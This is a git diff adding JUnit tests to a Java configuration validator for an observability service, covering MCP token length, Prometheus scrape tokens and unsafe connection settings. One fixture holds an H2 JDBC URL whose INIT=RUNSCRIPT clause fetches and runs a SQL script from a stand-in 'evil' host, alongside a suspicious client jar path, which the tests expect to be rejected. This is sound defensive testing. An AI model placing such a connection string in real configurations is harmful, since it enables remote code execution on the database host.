@@ -146,4 +146,41 @@ class ConfigValidatorTest {
         assertThat(ConfigService.bind(gemini).getAi().getLlm().getReasoningEffort()).isEqualTo("low");
         assertThat(has(validate(gemini.replace("effort=low", "effort=fast")), ConfigValidator.Level.ERROR, "obs.ai.llm.reasoning-effort")).isTrue();
     }
+
+    @Test
+    void tokensMustBeLongEnoughAndPrometheusAsksForOne() throws Exception {
+        List<ConfigValidator.Warning> ws = validate(BASE + String.join("\n",
+                "obs.ai.mcp.tokens[0].client=claude",
+                "obs.ai.mcp.tokens[0].token=too-short",
+                "obs.ai.mcp.tokens[1].client=copilot",
+                "obs.ai.mcp.tokens[1].token=0123456789abcdefghijklmnopqrstuvwxyz",
+                "obs.ai.mcp.tokens[2].client=empty",
+                ""));
+        assertThat(ws).anyMatch(w -> w.level() == ConfigValidator.Level.ERROR && w.key().equals("obs.ai.mcp.tokens[0].token")
+                && w.message().contains("at least 32"));
+        assertThat(ws).noneMatch(w -> w.key().equals("obs.ai.mcp.tokens[1].token"));
+        assertThat(ws).anyMatch(w -> w.key().equals("obs.ai.mcp.tokens[2].token") && w.message().contains("this assistant cannot connect"));
+        // scraping is not open by default: without a token, a note says how to scrape
+        assertThat(has(ws, ConfigValidator.Level.INFO, "obs.metrics.prometheus.token")).isTrue();
+        assertThat(ConfigService.bind(BASE).getMetrics().getPrometheus().isPublic()).isFalse();
+        assertThat(has(validate(BASE + "obs.metrics.prometheus.public=true\n"), ConfigValidator.Level.INFO, "obs.metrics.prometheus.token")).isFalse();
+        assertThat(has(validate(BASE + "obs.metrics.prometheus.token=abc\n"), ConfigValidator.Level.ERROR, "obs.metrics.prometheus.token")).isTrue();
+    }
+
+    @Test
+    void unsafeConnectionSettingsAndBadProxyAddressesAreErrors() throws Exception {
+        List<ConfigValidator.Warning> ws = validate(BASE + String.join("\n",
+                "obs.instances[0].database.url=jdbc:h2:mem:x;INIT=RUNSCRIPT FROM 'http://evil/x.sql'",
+                "obs.instances[0].jmx.enabled=true",
+                "obs.instances[0].jmx.url=service:jmx:remote+http://ebx:9990",
+                "obs.instances[0].jmx.client-jar=/tmp/evil.jar",
+                "obs.server.trusted-proxies=10.0.0.5, proxy.example.com, ::1",
+                ""));
+        assertThat(has(ws, ConfigValidator.Level.ERROR, "obs.instances[0].database.url")).isTrue();
+        assertThat(ws).anyMatch(w -> w.key().equals("obs.instances[0].jmx.client-jar") && w.message().contains("Only the JBoss"));
+        assertThat(ws).filteredOn(w -> w.key().equals("obs.server.trusted-proxies")).hasSize(1)
+                .allMatch(w -> w.message().contains("proxy.example.com"));
+        assertThat(ConfigService.bind(BASE + "obs.server.trusted-proxies=10.0.0.5, proxy.example.com, ::1\n").getServer().trustedProxyList())
+                .containsExactly("10.0.0.5", "::1");
+    }
 }
